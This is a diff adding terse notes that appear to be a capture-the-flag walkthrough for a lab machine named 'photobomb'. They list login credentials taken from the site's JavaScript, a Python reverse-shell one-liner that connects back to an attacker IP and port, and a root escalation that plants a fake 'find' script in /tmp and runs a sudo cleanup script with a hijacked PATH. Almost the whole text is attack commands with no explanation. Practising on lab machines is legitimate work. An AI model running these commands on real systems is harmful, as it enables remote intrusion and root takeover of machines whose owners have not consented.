@@ -1,0 +1,15 @@
+--> view-source:http://photobomb.htb/photobomb.js
+
+user: pH0t0
+pass: b1Mb!
+
+post-request + payload:
+
+export RHOST="10.10.16.21";export RPORT=4554;python3 -c 'import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("sh")'
+
+$ cd /tmp
+$ touch find
+$ echo "/bin/bash -p" > find
+$ chmod x find
+
+$ sudo PATH=/tmp:$PATH /opt/cleanup.sh
